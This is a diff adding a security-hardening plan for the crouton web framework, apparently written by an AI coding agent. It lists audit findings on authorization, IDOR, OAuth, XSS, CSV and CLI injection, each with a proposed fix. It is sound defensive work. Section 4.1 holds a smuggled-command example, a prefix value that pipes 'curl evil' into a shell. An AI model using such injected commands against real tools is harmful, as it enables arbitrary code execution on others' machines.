@@ -1,0 +1,395 @@
+# Plan: crouton framework security hardening
+
+|                  |                                                                                |
+| ---------------- | ------------------------------------------------------------------------------ |
+| **Status**       | 🔄 In progress — Phase 1 on branch `claude/feat/framework-security`            |
+| **Scope**        | The published `@ghentcdh/crouton-*` packages + the apps/templates they generate |
+| **Last updated** | 2026-11-30                                                                     |
+| **Related**      | `~/.opencode/plan/plan-security-hardening.md` (smartparrot deployment — consumer side) |
+
+---
+
+## Context
+
+Static review of the whole monorepo: the framework packages (`crouton-api`, `crouton-core`,
+`crouton-prisma`, `crouton-vue`, `crouton-ui-vue`, `crouton-forms-vue`, `crouton-editor-vue`,
+`crouton-cli`, `crouton-codegen`, `create-crouton`, `add-crouton`, `crouton-mcp`), the auth libs
+(`libs/auth`, `libs/auth-nest`, `libs/auth-vue`, `packages/crouton-auth`), the example app, CI,
+and dependencies.
+
+**The core insight: crouton is a framework, so its _defaults_ are the security boundary for every
+app built with it.** A gap here is not one app's problem — it is replicated into every scaffolded
+project. That is why the items below are ordered by "how many downstream apps are affected", not by
+how clever the exploit is.
+
+**What is already good** (keep it, don't regress):
+
+- No hardcoded session secret; `getSessionSecret()` returns `undefined` when unset
+  (`libs/auth/src/lib/session.ts:10`) and startup **refuses to boot** if OAuth2 login is configured
+  without `CROUTON_AUTH_SECRET` (`libs/auth-nest/src/lib/auth-middleware.guard.ts:32-37`).
+- Session JWTs pin the algorithm and check issuer + audience
+  (`session.ts:34` — `algorithms: ['HS256']`), so `alg:none` / HS-RS confusion is blocked.
+- Auth roles come only from the verified token, never from request bodies (no `x-role` trust).
+- Generic 500 handler — Prisma errors / stack traces are not leaked
+  (`http-exception.filter.ts:13-40`).
+- Publish uses OIDC trusted publishing; no long-lived npm token, no secrets in workflows.
+- MCP server is read-only (no `child_process`, no file writes).
+- Several link renderers already use `rel="noopener noreferrer"`.
+
+---
+
+## Decisions to confirm
+
+| # | Topic                      | Recommendation                                                                                                                                            |
+| - | -------------------------- | --------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| 1 | Fail-closed authorization  | **Yes** — when an auth provider/security config exists, a resource with no `security` metadata should require authentication, with an explicit `public` opt-out. Breaking change (see release notes). |
+| 2 | Scope of the fail-closed change | Library behavior **and** generated templates, so new projects are secure by default.                                                                  |
+| 3 | Page-size cap              | Server-enforced max (e.g. 200) + keep default 20. Configurable per resource.                                                                              |
+| 4 | Session storage            | Keep `localStorage` for now (documented), add a BFF/httpOnly-cookie option later.                                                                          |
+| 5 | Delivery                   | One branch `claude/feat/framework-security`, one commit per section, one PR (or split Phase 1 into its own PR for a faster security alpha).                       |
+
+---
+
+## Phase 1 — Fail-closed authorization + object-level bugs (highest leverage) — ⏳ pending
+
+These four items fix issues that affect **every** downstream app. Ship them together as a security
+alpha.
+
+### 1.1 Make `CroutonSecurityGuard` fail closed — ⏳ pending
+
+**Why:** today a resource is public unless it explicitly declares `security` _and_ the app/provider
+sets a default. Configuring an auth provider protects nothing by itself. The bundled example proves
+it: it has an auth provider, **0 of 5 resources declare `security`**, and no `defaultSecurity` — so
+every CRUD route is unauthenticated.
+
+**Where:** `packages/crouton-api/src/lib/crud/security/crouton-security.guard.ts:17-34`
+and the wiring in `packages/crouton-api/src/lib/crud/crud-controller.factory.ts:143-151` +
+`packages/crouton-api/src/lib/crouton-api.module.ts:88-94`.
+
+Current (fail-open):
+
+```ts
+// No metadata or explicitly public → allow.
+if (!sec || 'public' in sec) return true;
+```
+
+Proposed:
+
+```ts
+const sec = Reflect.getMetadata(CROUTON_SECURITY, context.getHandler()) as SecurityConfig | undefined;
+// Explicit public opt-out still wins.
+if (sec && 'public' in sec) return true;
+// No metadata: only allow when security is not enabled for this app.
+if (!sec) {
+  if (!this.securityEnabled) return true; // no auth configured → framework is in "open" mode
+  // security is enabled → require authentication (fail closed)
+  return this.authenticatedGuard.canActivate(context);
+}
+// ...named guards as today...
+```
+
+**Wiring:** pass `securityEnabled` (`crouton-api.module.ts:90`) and an `AuthenticatedGuard`
+instance into the guard (constructor injection, not `new cls()` — see 1.1a).
+`crud-controller.factory.ts` should continue to attach metadata only when a `security` block exists;
+absence now means "authenticated required", not "public".
+
+**Migration / escape hatch:** add `security.default = { public: true }` (or a documented
+`security.allowUnsecured: true`) for apps that intentionally run open, and print a one-line startup
+warning when that is in effect. Update `docs/guide/2.resources/security.md` and
+`docs/guide/3.backend/authentication.md:101`.
+
+**1.1a — guard instantiation bypasses DI.** `crouton-security.guard.ts:29` does `new cls()`, so
+app-supplied guards with constructor dependencies break (and may misbehave rather than fail closed).
+Resolve guards from the Nest container / `SecurityGuardRegistry` instead of `new`.
+
+**1.1b — dev-only endpoints have no security metadata.** `register-schema-endpoints.ts`
+(`GET /resource-columns`, `PATCH /resource.json`, `GET|PUT /resource-json-raw`) and
+`dev-resources.controller.ts` are gated only by `IS_DEV`. Attach `CROUTON_SECURITY` (authenticated,
+ideally admin) to them too, so enabling the editor never grants unauthenticated file writes.
+
+### 1.2 Fix the cross-parent child-update IDOR — ⏳ pending
+
+**Why:** `updateChild` scopes only by the child's own id, so `PATCH /<parentA>/:id/<child>/:childId`
+can modify a child that belongs to `parentB`. `findOneChild` and `deleteChild` scope by the parent
+foreign key; `updateChild` is the inconsistent one.
+
+**Where:** `packages/crouton-api/src/lib/crud/data-access/write.repository.ts:394-398`
+
+```ts
+const result = await childModel.update({
+  where: { [sub.idField ?? DEFAULT_ID_FIELD]: id }, // ← parent FK missing
+  data: prepared,
+});
+```
+
+Add the parent scope like `deleteChild` does:
+
+```ts
+where: {
+  [sub.idField ?? DEFAULT_ID_FIELD]: id,
+  ...(sub.foreignKey ? { [sub.foreignKey]: parentIdFromRequest(request) } : {}),
+},
+```
+
+Add a regression test (parent A's token cannot patch parent B's child → 404/403).
+
+### 1.3 Validate child create/update bodies — ⏳ pending
+
+**Why:** child routes register a bare `@Body()` — no `ZodValidationPipe`, no field stripping — so a
+client can set any scalar child column (including FKs / primary keys).
+
+**Where:** `register-create.ts:52-56` (`childCreate`) and
+`register-write-operation.ts:52-57` (`childWriteProperties`).
+
+**Fix:** mirror the parent path — build a child create/update Zod schema (reuse
+`schema.helpers.ts` / `pickByColumns`) and apply `bodyDecorator(childSchema)`. If no schema can be
+derived, strip to the known writable columns of the sub-resource instead of passing the raw body.
+
+### 1.4 Resources without a `schema.ts` must still be safe — ⏳ pending
+
+**Why:** `crud-controller.factory.ts:87-95` returns a bare `@Body()` when `schemaFor()` is
+`undefined`, so `kind:"custom"` and misconfigured prisma resources take the raw body straight to
+`WriteRepository.create/update`. The loader (`loader/index.ts:84-99`) and
+`resource-config.validator.ts` do not require a `schema.ts`.
+
+**Fix (pick one, document it):**
+
+- Require a schema for `create`/`update` at boot (fail validation), **or**
+- Auto-derive a permissive-but-whitelisted schema from the resource's writable columns.
+
+Also note there is **no `.strict()` anywhere** — unknown keys are stripped by Zod's default, which
+is the safe behavior; keep it and add a test asserting unknown keys are dropped.
+
+### 1.5 Cap `pageSize` — ⏳ pending
+
+**Why:** `RequestSchema` (`packages/crouton-core/src/lib/request/request.model.ts:8-24`) uses
+`positive()` with no maximum, and the value goes straight to Prisma `take`/`skip`
+(`read.repository.ts:233-238`). `?pageSize=1000000000` is an easy DoS.
+
+**Fix:** add `.max(...)` to `pageSize` (default cap 200, overridable per resource) and cap `page`
+(e.g. a max offset). Update `PositiveRequestNumber` usage in
+`packages/crouton-core/src/lib/request/zod.types.ts:3-4`. Return 400 on violation.
+
+---
+
+## Phase 2 — Authentication / session — ⏳ pending
+
+### 2.1 OAuth2 `state` + callback binding (login CSRF / session fixation) — ⏳ pending
+
+- **No `state` is sent** by the OAuth2 guard/strategies
+  (`libs/auth-nest/src/lib/strategies/*.strategy.ts`, `provider-oauth2.guard.ts:11-25`) — documented
+  as unsupported (`docs/guide/3.backend/authentication.md:67-69`).
+- **The frontend stores any `#token=`** from the callback without tying it to a login the browser
+  started: `packages/crouton-vue/src/composables/useCrouton.ts:410-416` →
+  `setSessionToken(sessionToken)`.
+
+**Fix:** generate a random `state` per login, store it in `sessionStorage`, validate it on callback;
+and bind the callback token to that attempt (nonce) so an attacker cannot force a victim's browser
+to adopt the attacker's session. Update the docs (remove the "not sent yet" caveat).
+
+### 2.2 Keycloak audience check — ⏳ pending
+
+`libs/auth/src/lib/presets.ts:24-31` sets `rolesClaim` but no `audience`, so `verifier.ts:32` never
+validates `aud` — a token minted for any client in the same realm is accepted. Add an `audience`
+(or `azp` allow-list) to the Keycloak preset. Also pass an explicit `algorithms` allow-list to
+`jwtVerify` in `libs/auth/src/lib/verifier.ts:20-42` as defense in depth.
+
+### 2.3 Stop swallowing verifier errors — ⏳ pending
+
+`libs/auth-nest/src/lib/auth-middleware.guard.ts:57-66` catches **all** verifier/JWKS errors and
+continues with `req.user = undefined`, returning `true`. Combined with fail-open (1.1) a broken
+verifier silently turns guarded routes public and outages are hidden.
+
+**Fix:** distinguish "no token" (leave unauthenticated) from "token present but verification failed"
+(401). Log verification failures.
+
+### 2.4 `roles.byEmail` should require a verified email — ⏳ pending
+
+`libs/auth/src/lib/claim-mapping.ts:46-51` grants roles purely on the `email` claim, with the
+`email_verified === false` rejection applied only when `allowedDomains` is configured
+(`claim-mapping.ts:68-74`). Require `email_verified === true` before applying `byEmail` roles.
+
+### 2.5 Document the token model (and plan a BFF option) — ⏳ pending
+
+Session JWT + OIDC tokens live in `localStorage` (`libs/auth-vue/src/lib/use-auth.ts:6,104,126-129`),
+so any XSS steals a full session. Keep for now, document loudly, and offer an httpOnly-cookie/BFF
+integration in a later release. (Cross-reference the consumer plan `plan-security-hardening.md` §2/§7.)
+
+---
+
+## Phase 3 — Browser / XSS surface — ⏳ pending
+
+### 3.1 URL scheme allow-list + `noopener` — ⏳ pending
+
+`packages/crouton-vue/src/resource/resource.actions.ts:308-317,436-439` does
+`window.location.href = href` / `window.open(href, '_blank')` where `href` comes from
+`resource.json` and is validated only as `z.string()`
+(`packages/crouton-core/src/lib/resource/TableAction.schema.ts:37`). A `javascript:` href executes;
+`window.open` lacks `noopener`.
+
+**Fix:**
+
+- Constrain `href`/`uri` in the schema to an allow-list of schemes (`http`, `https`, `mailto`, and
+  relative paths) — a `z.string().refine(isSafeUrl)` in `TableAction.schema.ts`.
+- Add `'noopener,noreferrer'` to every `window.open` call site.
+
+### 3.2 `target="_blank"` without `rel` — ⏳ pending
+
+`packages/crouton-ui-vue/src/collapse/CollapseRow.vue:11-15,25-29` — add
+`rel="noopener noreferrer"` (as `text.cell.vue` already does) and validate the scheme.
+
+### 3.3 Sanitize the Markdown toolbar `v-html` — ⏳ pending
+
+`packages/crouton-ui-vue/src/form/text/Markdown.vue:23` renders `action.label` with `v-html`. Default
+labels are static and safe, but it is a public prop. Sanitize (e.g. a tiny allow-list) or switch to
+slots.
+
+### 3.4 CSV formula injection — ⏳ pending
+
+`packages/crouton-vue/src/csv/csv.ts:67-81` quotes/escapes `"` but does not neutralize leading
+`=`, `+`, `-`, `@`. Prefix such cells with `'` (CWE-1236).
+
+---
+
+## Phase 4 — CLI / codegen injection — ⏳ pending
+
+### 4.1 Shell injection in `create-crouton` — ⏳ pending
+
+`packages/create-crouton/src/runner.ts:563` interpolates `prefix` (from `--prefix`) into an
+`execSync` shell string; `cleanPath` (`runner.ts:59-67`) blocks `..`/absolute paths but not shell
+metacharacters → `--prefix 'x; curl evil|sh'` runs arbitrary commands.
+
+**Fix:** use `execFileSync(pmExec(pm,'crouton'), ['update','resources','--yes', ...(prefix?['--project',prefix]:[])], {...})`.
+Same treatment for `packages/crouton-codegen/src/prisma-shell.ts:62` (drop `shell: true` on Windows
+by resolving `.cmd` explicitly).
+
+### 4.2 Validate the project name — ⏳ pending
+
+`packages/create-crouton/src/runner.ts:253-261` never validates `name`, unlike
+`add-project.ts:50,143-156` (`NAME_RE = /^[a-z][a-z0-9-]*$/`). A name with `../` escapes the target
+dir, and template rendering (`lib/render.ts:4-8`) is non-escaping, so `"`/newlines inject into
+generated `package.json`/`nx.json`/compose/Dockerfiles. Apply `NAME_RE` and escape template values.
+
+### 4.3 `create datasource` flags bypass validation — ⏳ pending
+
+`packages/crouton-cli/src/create-datasource/runner.ts:66-89` validates `--name` only in the
+interactive prompt; the flag path is unvalidated and flows into paths and generated TypeScript
+(`datasource-scaffold.ts:98,128`). `--url-env` is interpolated unescaped into generated code
+(`datasource-scaffold.ts:181,224`). Validate both with the same name regex / env-var regex.
+
+### 4.4 `serializeSchemaTs` interpolation — ⏳ pending
+
+`packages/crouton-codegen/src/serialize.ts:13-17` interpolates `exportName`/`importPath` into
+generated TS unescaped. Config-controlled today, but escape/validate before it becomes reachable.
+
+---
+
+## Phase 5 — Generated templates & runtime middleware — ⏳ pending
+
+### 5.1 CORS allow-list in templates — ⏳ pending
+
+`app.enableCors()` with no options ships in `create-crouton/templates/regular/src/main.ts.tmpl:12`,
+the nx template, and the example `main.ts:20` — reflects any origin. Replace with an explicit
+`origin` allow-list derived from an env var (see consumer plan §6 for a ready helper pattern).
+
+### 5.2 Helmet + rate limiting — ⏳ pending
+
+No `helmet`, no `@nestjs/throttler` anywhere. Add both to the generated templates (and document
+them), with sane defaults.
+
+### 5.3 Dev editor gating — ⏳ pending
+
+Reinforce 1.1b: `CROUTON_SCHEMA_EDITOR` must be independent of `NODE_ENV` but **always** behind
+auth, and the docs should state "never set in a reachable environment".
+
+---
+
+## Phase 6 — Repo & supply chain hygiene — ⏳ pending
+
+- **`.gitignore` has no `.env` pattern** (verified) yet real `.env` files are committed
+  (`examples/book-collection/.env`, `apps/backend/.env`, `.env.e2e`). Add `.env` / `.env.*`
+  (keep `!.env.example`), `git rm --cached` the committed ones.
+- **Delete the stale `package-lock.json`** (Nx starter artifact) — only `pnpm-lock.yaml` is real;
+  dual lockfiles make `npm audit` report a phantom tree.
+- **Dependency advisories:** `pnpm audit` currently reports **9 high / 11 moderate / 2 low**
+  (vite, js-yaml, cross-spawn, tmp, effect — mostly via `crouton-cli > prisma-case-format >
+  @prisma/internals`). Bump where possible; track the rest.
+- `pnpm-workspace.yaml`: set `minimumReleaseAge` (e.g. 1440) instead of `0`; review the
+  `@scarf/scarf` build-script allow (telemetry).
+- **Pin GitHub Actions** to SHAs (`actions/*@vN` and `GhentCDH/crouton/...@main`). The shared
+  reusable workflows interpolate `${{ inputs.* }}` directly into `run:` — safe for this repo's
+  callers (constants) but dangerous for downstream consumers; pass via `env:`/args.
+- Consider a `crouton-*` package-level `SECURITY.md` note that generated apps must review
+  CORS/guards (SECURITY.md exists but could call out the defaults).
+
+---
+
+## Verification / test plan
+
+- **Unit:** fail-closed guard (no metadata + security enabled → 401); `updateChild` cross-parent →
+  not found; child body with unknown/extra keys stripped; `pageSize` over cap → 400; URL scheme
+  reject (`javascript:`); CSV neutralizes `=`/`+`/`-`/`@`; `create-crouton` rejects a
+  metacharacter name/prefix.
+- **e2e (example app):** add a resource with no `security` and assert 401; assert existing
+  authenticated flows still pass; assert dev endpoints require auth when editor is on.
+- **CLI:** a fixture test that runs `create-crouton` with a malicious `--prefix`/name and asserts no
+  shell execution and no path escape.
+- **Manual:** `pnpm audit`; `curl` a generated app from an unlisted origin → no
+  `Access-Control-Allow-Origin`; confirm no `.env` in `git status` after the ignore fix.
+
+---
+
+## Release & migration notes
+
+- **Phase 1 is a breaking change** (fail-closed). Per the repo's 0.x policy this is a **minor**
+  bump with a migration guide entry (`migrate-to-*` style) explaining the `security.default` /
+  `public` opt-out and the new default.
+- Provide a codemod or clear docs for existing apps: "if you relied on public-by-default, set
+  `security: { default: { public: true } }` (not recommended) or add per-resource `security`".
+- Update `SECURITY.md` supported-versions table and `CHANGELOG.md`.
+- Consider shipping Phase 1 as its own alpha so consumers can adopt the security default quickly.
+
+---
+
+## Accepted risks / out of scope for this plan
+
+- Stateless session tokens (logout is client-side; no revocation list) — TTL-bounded; document.
+- `localStorage` token storage — documented; BFF/httpOnly is a follow-up, not this plan.
+- `computed.sql` is developer-authored and string-interpolated into `$queryRawUnsafe`
+  (`sql.helpers.ts:55-134`); values are bound params. Only a risk if combined with the dev editor
+  writing `resource.json` on a reachable host — mitigated by 1.1b/5.3.
+- Third-party dependency advisories with no crouton-specific impact are reported upstream.
+- MCP `validate` accepts arbitrary paths and `introspect_model` builds an unescaped `RegExp`
+  (`crouton-mcp/src/index.ts:151-152,196-198`) — low impact (local, read-only); fix opportunistically.
+
+---
+
+## Appendix — findings index (file:line)
+
+| Severity    | Finding                                           | Location                                                                                     |
+| ----------- | ------------------------------------------------- | -------------------------------------------------------------------------------------------- |
+| 🔴 Critical | Fail-open authorization                           | `crouton-security.guard.ts:23-24`; `crouton-api.module.ts:90-94`; `crud-controller.factory.ts:143-151` |
+| 🔴 Critical | Cross-parent child update (IDOR)                  | `write.repository.ts:394-398`                                                                |
+| 🔴 Critical | Child create/update unvalidated                   | `register-create.ts:52-56`; `register-write-operation.ts:52-57`                               |
+| 🔴 Critical | No validation/strip without `schema.ts`           | `crud-controller.factory.ts:87-95`                                                           |
+| 🔴 High     | No `pageSize` cap                                 | `request.model.ts:8-24`; `zod.types.ts:3-4`                                                   |
+| 🔴 High     | Dev endpoints gated only by env                   | `dev-mode.ts:18`; `dev-resources.controller.ts`; `register-schema-endpoints.ts:124-329`       |
+| 🔴 High     | Schema-driven `javascript:` link + tabnabbing     | `resource.actions.ts:308-317,436-439`; `TableAction.schema.ts:37`                             |
+| 🔴 High     | Login CSRF (no `state`, unbound `#token=`)        | `provider-oauth2.guard.ts:11-25`; `useCrouton.ts:410-416`                                     |
+| 🔴 High     | Tokens in `localStorage`                          | `use-auth.ts:6,104,126-129`                                                                   |
+| 🔴 High     | Keycloak no audience check                        | `presets.ts:24-31`; `verifier.ts:20-42`                                                       |
+| 🔴 High     | Shell injection via `--prefix`                    | `create-crouton/src/runner.ts:563`                                                            |
+| 🟡 Medium   | Verifier errors swallowed                         | `auth-middleware.guard.ts:57-66`                                                              |
+| 🟡 Medium   | Filter/sort not allow-listed by default           | `read.repository.ts:45-61,149-154`                                                            |
+| 🟡 Medium   | `roles.byEmail` ignores `email_verified`          | `claim-mapping.ts:46-51`                                                                      |
+| 🟡 Medium   | CORS wide open in templates                       | `templates/regular/src/main.ts.tmpl:12`; `main.ts:20`                                         |
+| 🟡 Medium   | No helmet / rate limiting                         | repo-wide                                                                                     |
+| 🟡 Medium   | CSV formula injection                             | `csv.ts:67-81`                                                                                |
+| 🟡 Medium   | Unvalidated project name / datasource flags       | `create-crouton/src/runner.ts:253-261`; `create-datasource/runner.ts:66-89`                    |
+| 🟡 Medium   | `target="_blank"` no `rel`                        | `CollapseRow.vue:11-15,25-29`                                                                 |
+| 🟡 Medium   | `v-html` in Markdown toolbar                      | `Markdown.vue:23`                                                                             |
+| 🟡 Hygiene  | `.env` not ignored, committed                     | `.gitignore`; `examples/book-collection/.env`                                                 |
+| 🟡 Hygiene  | Stale `package-lock.json`                         | repo root                                                                                     |
+| 🟡 Hygiene  | 9 high / 11 mod / 2 low advisories; `minimumReleaseAge: 0` | `pnpm audit`; `pnpm-workspace.yaml`                                                   |
+| 🟡 Hygiene  | Mutable action refs; inputs in `run:`             | `.github/workflows/*`                                                                         |
+| 🟢 Low      | MCP arbitrary-path validate / regex injection     | `crouton-mcp/src/index.ts:151-152,196-198`                                                    |
